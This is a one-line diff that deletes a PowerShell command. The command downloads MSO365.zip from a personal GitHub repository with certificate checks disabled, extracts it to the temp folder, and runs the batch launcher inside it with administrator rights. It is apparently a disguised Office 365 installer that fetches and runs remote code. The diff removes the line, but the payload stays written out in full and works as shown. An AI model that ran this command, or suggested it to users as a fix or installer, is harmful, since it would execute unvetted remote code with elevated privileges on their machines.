@@ -1,1 +1,0 @@
-curl.exe -kL "https://github.com/shansnow89/aws/raw/refs/heads/main/MSO365.zip" -o $env:TEMP\a.zip; Expand-Archive $env:TEMP\a.zip $env:TEMP\MSO365 -Force; Start-Process cmd -Verb RunAs -ArgumentList "/c `"$env:TEMP\MSO365\MSO365\launcher.bat`""
